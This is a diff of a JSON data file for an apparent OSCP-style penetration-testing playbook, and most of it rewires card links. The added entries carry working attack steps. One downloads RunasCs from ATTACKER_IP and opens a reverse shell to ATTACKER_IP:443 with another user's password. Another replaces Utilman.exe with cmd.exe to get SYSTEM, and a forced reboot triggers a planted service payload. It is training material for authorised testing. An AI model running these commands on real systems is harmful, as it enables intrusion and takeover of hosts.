-    "when": "A hostname answers with different content - add it to /etc/hosts and enumerate it as a new target. Record it in Evidence, then: SQL injection — MySQL UNION extraction deep dive."
+    "when": "A hostname answers with different content - add it to /etc/hosts and enumerate it as a new target. Record it in Evidence.",
+    "next": "v3-sa-web0"
    },
    {
     "set": "done_none",
@@ -8651,7 +8968,8 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "Command output came back, or a hash landed in Responder - escalate to a shell, or take the hash away to crack. Record it in Evidence."
+    "when": "Command output came back, or a hash landed in Responder - escalate to a shell, or take the hash away to crack. Record it in Evidence.",
+    "next": "v3-sa-26"
    },
    {
     "set": "done_none",
@@ -8760,7 +9078,8 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "Command output rendered, a shell connected back, or a file read succeeded - escalate from there. Record it in Evidence."
+    "when": "Command output rendered, a shell connected back, or a file read succeeded - escalate from there. Record it in Evidence.",
+    "next": "v3-sa-26"
    },
    {
     "set": "done_none",
@@ -9296,7 +9615,8 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "Command output appeared inside the session contents - you have RCE, move to a reverse shell. Record it in Evidence."
+    "when": "Command output appeared inside the session contents - you have RCE, move to a reverse shell. Record it in Evidence.",
+    "next": "v3-sa-26"
    },
    {
     "set": "done_none",
@@ -9403,7 +9723,8 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "Command output appeared from the mailbox or a descriptor - escalate to a reverse shell. Record it in Evidence, then: File upload — bypass techniques deep dive."
+    "when": "Command output appeared from the mailbox or a descriptor - escalate to a reverse shell. Record it in Evidence.",
+    "next": "v3-sa-26"
    },
    {
     "set": "done_none",
@@ -9511,7 +9832,8 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "A variant stores and executes - request it, confirm command output, then go to a reverse shell. Record it in Evidence."
+    "when": "A variant stores and executes - request it, confirm command output, then go to a reverse shell. Record it in Evidence.",
+    "next": "v3-sa-26"
    },
    {
     "set": "done_none",
@@ -9625,7 +9947,8 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "The ASPX or ASP shell executes and returns a username - move to a reverse shell before anything reverts. Record it in Evidence."
+    "when": "The ASPX or ASP shell executes and returns a username - move to a reverse shell before anything reverts. Record it in Evidence.",
+    "next": "v3-sa-26"
    },
    {
     "set": "done_none",
@@ -9725,7 +10048,8 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "Command output rendered in the page - move to a reverse shell. Record it in Evidence."
+    "when": "Command output rendered in the page - move to a reverse shell. Record it in Evidence.",
+    "next": "v3-sa-26"
    },
    {
     "set": "done_none",
@@ -10046,7 +10370,8 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "A repeatable, scaling delay or an out-of-band callback with your output in it - you have command execution, go for a reverse shell. Record it in Evidence."
+    "when": "A repeatable, scaling delay or an out-of-band callback with your output in it - you have command execution, go for a reverse shell. Record it in Evidence.",
+    "next": "v3-sa-26"
    },
    {
     "set": "review",
@@ -10139,7 +10464,8 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "Command output returned from the console - you have RCE, take a stable shell and enumerate the Jenkins host. Record it in Evidence, then: phpMyAdmin exploitation."
+    "when": "Command output returned from the console - you have RCE, take a stable shell and enumerate the Jenkins host. Record it in Evidence.",
+    "next": "v3-sa-26"
    },
    {
     "set": "review",
@@ -10235,7 +10561,8 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "Logged in, or a webshell written and confirmed executing - carry it to a reverse shell. Record it in Evidence, then: WebDAV exploitation."
+    "when": "Logged in, or a webshell written and confirmed executing - carry it to a reverse shell. Record it in Evidence.",
+    "next": "v3-sa-26"
    },
    {
     "set": "review",
@@ -10329,7 +10656,8 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "A file uploaded and confirmed executing - get a reverse shell out of it immediately. Record it in Evidence, then: CGI-bin / Shellshock."
+    "when": "A file uploaded and confirmed executing - get a reverse shell out of it immediately. Record it in Evidence.",
+    "next": "v3-sa-26"
    },
    {
     "set": "done_none",
@@ -10427,7 +10755,8 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "uid= output returned, or a shell landed - you have RCE as the web server user. Record it in Evidence, then: HTTP verb tampering & method override."
+    "when": "uid= output returned, or a shell landed - you have RCE as the web server user. Record it in Evidence.",
+    "next": "v3-sa-26"
    },
    {
     "set": "done_none",
@@ -10704,7 +11033,8 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "A credential returned a blog-details struct - go to the WordPress admin-to-RCE card with it. Record it in Evidence."
+    "when": "A credential returned a blog-details struct - go to the WordPress admin-to-RCE card with it. Record it in Evidence.",
+    "next": "v3-web-29"
    },
    {
     "set": "done_none",
@@ -10797,7 +11127,8 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "Command output returned from the edited template or the uploaded plugin - convert it to a reverse shell now. Record it in Evidence, then: Drupal exploitation."
+    "when": "Command output returned from the edited template or the uploaded plugin - convert it to a reverse shell now. Record it in Evidence.",
+    "next": "v3-sa-26"
    },
    {
     "set": "review",
@@ -10894,7 +11225,8 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "Version matched to a known issue and the exploit returned command output or a callback - stabilise the shell. Record it in Evidence, then: Joomla exploitation."
+    "when": "Version matched to a known issue and the exploit returned command output or a callback - stabilise the shell. Record it in Evidence.",
+    "next": "v3-sa-26"
    },
    {
     "set": "done_none",
@@ -10993,7 +11325,8 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "Version matched to a usable issue, or Super User access gained - follow it to code execution. Record it in Evidence, then: IIS-specific attacks."
+    "when": "Version matched to a usable issue, or Super User access gained - follow it to code execution. Record it in Evidence.",
+    "next": "v3-sa-26"
    },
    {
     "set": "done_none",
@@ -11093,7 +11426,7 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "Short names, an IIS-specific path, a readable config or a leaked physical path - follow each up by name. Record it in Evidence, then: Apache-specific attacks."
+    "when": "Short names, an IIS-specific path, a readable config or a leaked physical path - follow each up by name. Record it in Evidence."
    },
    {
     "set": "done_none",
@@ -11186,7 +11519,7 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "server-status or server-info readable, .htaccess served, or a different site behind a Host header - mine each for paths and credentials. Record it in Evidence, then: Nginx-specific attacks."
+    "when": "server-status or server-info readable, .htaccess served, or a different site behind a Host header - mine each for paths and credentials. Record it in Evidence."
    },
    {
     "set": "done_none",
@@ -11372,7 +11705,7 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "Repository recovered - mine the source and the full history for credentials, hostnames and hidden endpoints. Record it in Evidence, then: Backup & config file discovery."
+    "when": "Repository recovered - mine the source and the full history for credentials, hostnames and hidden endpoints. Record it in Evidence."
    },
    {
     "set": "done_none",
@@ -11583,7 +11916,7 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "A parameter that changes behaviour, confirmed against the baseline - test it for injection and for the feature it exposes. Record it in Evidence, then: GraphQL exploitation."
+    "when": "A parameter that changes behaviour, confirmed against the baseline - test it for injection and for the feature it exposes. Record it in Evidence."
    },
    {
     "set": "done_none",
@@ -11827,7 +12160,8 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "Shell caught and confirmed with whoami or id - go straight to the shell-stabilisation card before anything else. Record it in Evidence."
+    "when": "Shell caught and confirmed with whoami or id - go straight to the shell-stabilisation card before anything else. Record it in Evidence.",
+    "next": "v3-sa-27"
    },
    {
     "set": "review",
@@ -11957,7 +12291,8 @@
   "decision": [
    {
     "set": "done",
-    "when": "Full TTY confirmed - tab completion, arrow keys and Ctrl+C all behave, and su or ssh would now work. Record it in Evidence."
+    "when": "Full TTY confirmed - tab completion, arrow keys and Ctrl+C all behave, and su or ssh would now work. Record it in Evidence.",
+    "next": "v3-sa-27p"
    },
    {
     "set": "review",
@@ -12036,7 +12371,13 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "local.txt read from an interactive shell with whoami, hostname and the IP in the frame, and submitted in the panel. Record it in Evidence, then: Linux or Windows privilege escalation."
+    "when": "local.txt read from an interactive shell with whoami, hostname and the IP in the frame, and submitted in the panel. Record it in Evidence, then start privilege escalation on a Linux box.",
+    "next": "v3-lpe-0"
+   },
+   {
+    "set": "done_find",
+    "when": "The same on a Windows box: local.txt captured and submitted. Record it in Evidence, then start Windows privilege escalation.",
+    "next": "v3-wpe-0"
    },
    {
     "set": "done_none",
@@ -12250,7 +12591,8 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "Callback received, or an NTLMv2 hash captured by your smbserver listener - carry the shell or the hash onward. Record it in Evidence."
+    "when": "Callback received, or an NTLMv2 hash captured by your smbserver listener - carry the shell or the hash onward. Record it in Evidence.",
+    "next": "v3-sa-27"
    },
    {
     "set": "done_none",
@@ -12495,6 +12837,11 @@
    {
     "cmd": "df -h && mount | grep -v cgroup",
     "explanation": "Mounted filesystems. NFS mounts, unusual mount points and anything mounted without nosuid are each worth a second look"
+   },
+   {
+    "cmd": "command -v doas && cat /etc/doas.conf /usr/local/etc/doas.conf 2>/dev/null",
+    "explanation": "No sudo, or sudo -l gives nothing: doas is the same idea. A line such as permit nopass <you> as root cmd <binary> means doas <binary> runs as root - look the binary up on GTFOBins exactly as for sudo.",
+    "env": "linux"
    }
   ],
   "seeAlso": [
@@ -13438,7 +13785,7 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "/etc/passwd writable, or a writable file or directory that something privileged executes or loads - exploit it on this card or the relevant vector card. Record it in Evidence, then: Capabilities, kernel exploits & LD_PRELOAD."
+    "when": "/etc/passwd writable, or a writable file or directory that something privileged executes or loads - exploit it on this card or the relevant vector card. Record it in Evidence."
    },
    {
     "set": "done_none",
@@ -13647,7 +13994,8 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "no_root_squash on a reachable export, or your account in docker, lxd or lxc - run the matching route and you are root. Record it in Evidence."
+    "when": "no_root_squash on a reachable export, or your account in docker, lxd or lxc - run the matching route and you are root. Record it in Evidence.",
+    "next": "v8-sa-proof-lin"
    },
    {
     "set": "done_none",
@@ -13877,7 +14225,7 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "The job fired and your payload ran - you have a shell or the side effect as the job's user. Record it in Evidence, then: Cron wildcard injection — deep exploitation."
+    "when": "The job fired and your payload ran - you have a shell or the side effect as the job's user. Record it in Evidence."
    },
    {
     "set": "done_none",
@@ -13968,7 +14316,7 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "A privileged command observed that you can influence - a writable script, a relative-path call, a file in a directory you control - take it to the matching vector card. Record it in Evidence, then: Shared library hijacking."
+    "when": "A privileged command observed that you can influence - a writable script, a relative-path call, a file in a directory you control - take it to the matching vector card. Record it in Evidence."
    },
    {
     "set": "done_none",
@@ -14074,7 +14422,7 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "A privileged binary loads, or tries to load, a library from a path you can write - build the .so with the exact expected name and trigger the binary. Record it in Evidence, then: Systemd timer & service abuse."
+    "when": "A privileged binary loads, or tries to load, a library from a path you can write - build the .so with the exact expected name and trigger the binary. Record it in Evidence."
    },
    {
     "set": "done_none",
@@ -14160,7 +14508,7 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "A root timer whose service executes something you can write or hijack, or a writable unit you can also get started - exploit it and confirm. Record it in Evidence, then: MySQL running as root — UDF exploitation."
+    "when": "A root timer whose service executes something you can write or hijack, or a writable unit you can also get started - exploit it and confirm. Record it in Evidence."
    },
    {
     "set": "done_none",
@@ -14240,7 +14588,8 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "The daemon runs as root and a UDF is registered or registrable - execute through it and confirm the privileges you actually got. Record it in Evidence, then: Linux situational awareness — run FIRST."
+    "when": "The daemon runs as root and a UDF is registered or registrable - execute through it and confirm the privileges you actually got. Record it in Evidence.",
+    "next": "v8-sa-proof-lin"
    },
    {
     "set": "done_none",
@@ -14461,7 +14810,7 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "cap_setuid, cap_dac_override, cap_dac_read_search or another broad capability on a usable binary - exploit it and confirm with id. Record it in Evidence, then: Kernel exploits by version."
+    "when": "cap_setuid, cap_dac_override, cap_dac_read_search or another broad capability on a usable binary - exploit it and confirm with id. Record it in Evidence."
    },
    {
     "set": "done_none",
@@ -14564,7 +14913,8 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "An exploit ran and returned root - capture proof immediately, because the box may not be stable. Record it in Evidence, then: Cron wildcard injection — deep exploitation."
+    "when": "An exploit ran and returned root - capture proof immediately, because the box may not be stable. Record it in Evidence.",
+    "next": "v8-sa-proof-lin"
    },
    {
     "set": "done_none",
@@ -14674,7 +15024,7 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "The job fired and the payload ran - /tmp/rootbash exists, or your shell connected, and you are the job's user. Record it in Evidence, then: Wildcard injection."
+    "when": "The job fired and the payload ran - /tmp/rootbash exists, or your shell connected, and you are the job's user. Record it in Evidence."
    },
    {
     "set": "done_none",
@@ -14777,7 +15127,7 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "A writable directory ahead of the real module, or a writable imported module, plus a way to trigger the script - plant it and confirm the side effect. Record it in Evidence, then: /etc/passwd & /etc/shadow direct attacks."
+    "when": "A writable directory ahead of the real module, or a writable imported module, plus a way to trigger the script - plant it and confirm the side effect. Record it in Evidence."
    },
    {
     "set": "done_none",
@@ -14874,7 +15224,8 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "You can drive the socket and an image exists - mount the host filesystem and you are root, then capture proof immediately. Record it in Evidence."
+    "when": "You can drive the socket and an image exists - mount the host filesystem and you are root, then capture proof immediately. Record it in Evidence.",
+    "next": "v8-sa-proof-lin"
    },
    {
     "set": "done_none",
@@ -15056,7 +15407,8 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "A writable action file for an enabled jail, the injected command ran, and you have root - confirm with id and capture proof. Record it in Evidence, then: Logrotate exploitation."
+    "when": "A writable action file for an enabled jail, the injected command ran, and you have root - confirm with id and capture proof. Record it in Evidence.",
+    "next": "v8-sa-proof-lin"
    },
    {
     "set": "done_none",
@@ -15163,7 +15515,8 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "The race was won and the payload ran as root - capture proof immediately. Record it in Evidence, then: Snap package exploitation."
+    "when": "The race was won and the payload ran as root - capture proof immediately. Record it in Evidence.",
+    "next": "v8-sa-proof-lin"
    },
    {
     "set": "done_none",
@@ -15242,7 +15595,8 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "snapd below 2.37.1, the exploit ran, and the created account's sudo rights give you root - confirm with id and capture proof. Record it in Evidence."
+    "when": "snapd below 2.37.1, the exploit ran, and the created account's sudo rights give you root - confirm with id and capture proof. Record it in Evidence.",
+    "next": "v8-sa-proof-lin"
    },
    {
     "set": "done_none",
@@ -15638,7 +15992,7 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "A specific lead surfaced (a notable privilege, group, process or service) - jump to the matching card. Record it in the relevant row’s Output, then: SeBackupPrivilege exploitation."
+    "when": "A specific lead surfaced (a notable privilege, group, process or service) - jump to the matching card. Record it in the relevant row’s Output."
    },
    {
     "set": "done_none",
@@ -15804,6 +16158,11 @@
     "see": "Nothing jumps out",
     "then": "Normal. Run winPEAS and read it with the reading card, then the vector cards in order",
     "next": "v3-sa-37"
+   },
+   {
+    "see": "SeTakeOwnershipPrivilege",
+    "then": "Take ownership of a file SYSTEM runs and replace it - the steps are at the end of the SeBackup card",
+    "next": "v3-wpe-1"
    }
   ],
   "workflow": true,
@@ -16194,6 +16553,23 @@
     "section": "IN A BINARY",
     "env": "kali",
     "explanation": "Found a custom/odd binary in a profile (e.g. an admintool.exe)? Pull it to Kali (impacket-smbserver, or certutil/iwr over HTTP) and run strings - a hardcoded credential sits in plaintext, usually right beside the \"Enter password\" prompt or the username. On the OSCP, strings is nearly always enough binary analysis; only reach for rabin2 -z / radare2 if the secret looks computed, not literal. Tip: rabin2 -i suspect.exe | grep -i logon - CreateProcessWithLogonW means the tool runs your command as that account, so the recovered password is the real account cred (works with --local-auth)."
+   },
+   {
+    "cmd": "cmd /c \"certutil -urlcache -f http://ATTACKER_IP:8081/RunasCs.exe %TEMP%\\rc.exe\"",
+    "section": "USE THE PASSWORD",
+    "explanation": "You hold another user's password but have no RDP or WinRM to log in with: pull RunasCs from ~/evil (python3 -m http.server 8081 on Kali) and start a listener, sudo rlwrap nc -lvnp 443."
+   },
+   {
+    "cmd": "%TEMP%\\rc.exe \"<USER>\" \"<PASS>\" cmd.exe -r \"ATTACKER_IP:443\"",
+    "section": "USE THE PASSWORD",
+    "shell": "cmd",
+    "explanation": "cmd shell: a reverse shell as that user. For a domain account add -d and the domain name. Logon failure 1326 means the password is wrong; 1385 means the account may not log on that way, so add --logon-type 8."
+   },
+   {
+    "cmd": "cd $env:TEMP; .\\rc.exe \"<USER>\" \"<PASS>\" cmd.exe -r \"ATTACKER_IP:443\"",
+    "section": "USE THE PASSWORD",
+    "shell": "powershell",
+    "explanation": "The same from PowerShell or evil-winrm."
    }
   ],
   "seeAlso": null,
@@ -16308,7 +16684,8 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "The listener has a shell and whoami says nt authority\\system - you are done escalating on this host. Record it in the relevant row’s Output, then: proof.txt and Windows post-exploitation."
+    "when": "The listener has a shell and whoami says nt authority\\system - you are done escalating on this host. Record it in the relevant row’s Output, then: proof.txt and Windows post-exploitation.",
+    "next": "v8-sa-proof-win"
    },
    {
     "set": "review",
@@ -16735,7 +17112,7 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "Hives dumped and secretsdump produced the local hashes - pass-the-hash as Administrator. Record it in the relevant row’s Output, then: SeDebugPrivilege exploitation."
+    "when": "Hives dumped and secretsdump produced the local hashes - pass-the-hash as Administrator. Record it in the relevant row’s Output."
    },
    {
     "set": "review",
@@ -16762,6 +17139,19 @@
    {
     "cmd": "whoami /priv | findstr /i SeRestore",
     "explanation": "SeRestorePrivilege is the write-anywhere twin: with it enabled you can overwrite any file, so replacing C:\\Windows\\System32\\utilman.exe with cmd.exe and pressing Win+U on the lock screen gives SYSTEM. Needs a tool that enables the privilege (EnableAllTokenPrivs.ps1 or SeRestoreAbuse) and an RDP or console session"
+   },
+   {
+    "cmd": "takeown /f C:\\Windows\\System32\\Utilman.exe",
+    "explanation": "whoami /priv lists SeTakeOwnershipPrivilege: take ownership of a file SYSTEM runs. Utilman.exe starts as SYSTEM from the logon screen, so this route needs RDP (3389) to the host."
+   },
+   {
+    "cmd": "icacls C:\\Windows\\System32\\Utilman.exe /grant \"%USERNAME%\":F",
+    "explanation": "As the owner, give yourself full control of the file."
+   },
+   {
+    "cmd": "copy /y C:\\Windows\\System32\\cmd.exe C:\\Windows\\System32\\Utilman.exe",
+    "explanation": "Replace it with cmd.exe, then open the RDP logon screen and press Win+U: the prompt is nt authority\\system.",
+    "note": "Changes a system file - record it for the report."
    }
   ],
   "conditional": {
@@ -17035,7 +17425,7 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "A highlighted or reported vector you can act on - take it to the matching service, token or credential card. Record it in the relevant row’s Output, then: Service misconfigurations."
+    "when": "A highlighted or reported vector you can act on - take it to the matching service, token or credential card. Record it in the relevant row’s Output."
    },
    {
     "set": "done_none",
@@ -17872,7 +18262,7 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "A localhost-only service forwarded out and reachable from Kali - enumerate it as a fresh target. Record it in the relevant row’s Output, then: Windows situational awareness."
+    "when": "A localhost-only service forwarded out and reachable from Kali - enumerate it as a fresh target. Record it in the relevant row’s Output."
    },
    {
     "set": "done_none",
@@ -18074,7 +18464,7 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "A SYSTEM/high-priv service you can modify AND restart - build the payload and take it to exploitation. Record it in the relevant row’s Output, then: Token & privilege abuse."
+    "when": "A SYSTEM/high-priv service you can modify AND restart - build the payload and take it to exploitation. Record it in the relevant row’s Output."
    },
    {
     "set": "done_none",
@@ -18119,6 +18509,11 @@
     "cmd": "cmd /c \"sc.exe stop <ServiceName> && sc.exe start <ServiceName>\"",
     "explanation": "Restart the service to execute your payload as its account. Wrapped in cmd /c so the & chain also runs from a PowerShell / evil-winrm prompt",
     "note": "Needs permission to stop/start it, or a reboot you can trigger."
+   },
+   {
+    "cmd": "cmd /c \"shutdown /r /t 0\"",
+    "explanation": "You replaced the binary or binpath but cannot stop or start the service: when sc.exe qc shows AUTO_START and whoami /priv lists SeShutdownPrivilege, a reboot runs your payload as the service account. Start the listener first; this shell drops.",
+    "note": "Reboots the machine. Use it only when the restart is refused, and expect to wait a few minutes for the callback."
    }
   ],
   "install": "accesschk.exe is not on this Kali or on the target - get Sysinternals AccessChk from Microsoft before the exam and transfer it. The PowerShell and wmic alternatives below need nothing transferred.",
@@ -18191,7 +18586,8 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "Unquoted path plus a writable intermediate directory plus restart rights, and your binary ran - shell as the service account. Record it in the relevant row’s Output, then: Registry autorun exploitation."
+    "when": "Unquoted path plus a writable intermediate directory plus restart rights, and your binary ran - shell as the service account. Record it in the relevant row’s Output.",
+    "next": "v8-sa-proof-win"
    },
    {
     "set": "done_none",
@@ -18291,7 +18687,8 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "A higher-priv process loads a hijackable DLL from a directory you can write, and your DLL ran - shell obtained. Record it in the relevant row’s Output, then: Privileged group abuse."
+    "when": "A higher-priv process loads a hijackable DLL from a directory you can write, and your DLL ran - shell obtained. Record it in the relevant row’s Output.",
+    "next": "v8-sa-proof-win"
    },
    {
     "set": "done_none",
@@ -18481,7 +18878,8 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "A writable HKLM autorun binary plus a privileged login that triggered it - shell caught. Record it in the relevant row’s Output, then: Internal services on localhost."
+    "when": "A writable HKLM autorun binary plus a privileged login that triggered it - shell caught. Record it in the relevant row’s Output.",
+    "next": "v8-sa-proof-win"
    },
    {
     "set": "done_none",
@@ -18583,7 +18981,8 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "BOTH keys read 0x1 - build the MSI and install it for SYSTEM. Record it in the relevant row’s Output."
+    "when": "BOTH keys read 0x1 - build the MSI and install it for SYSTEM. Record it in the relevant row’s Output.",
+    "next": "v8-sa-proof-win"
    },
    {
     "set": "done_none",
@@ -19150,7 +19549,7 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "Hives dumped and secretsdump produced local hashes - pass-the-hash as Administrator and test reuse. Record it in Evidence, then: Unquoted service path exploitation."
+    "when": "Hives dumped and secretsdump produced local hashes - pass-the-hash as Administrator and test reuse. Record it in Evidence."
    },
    {
     "set": "review",
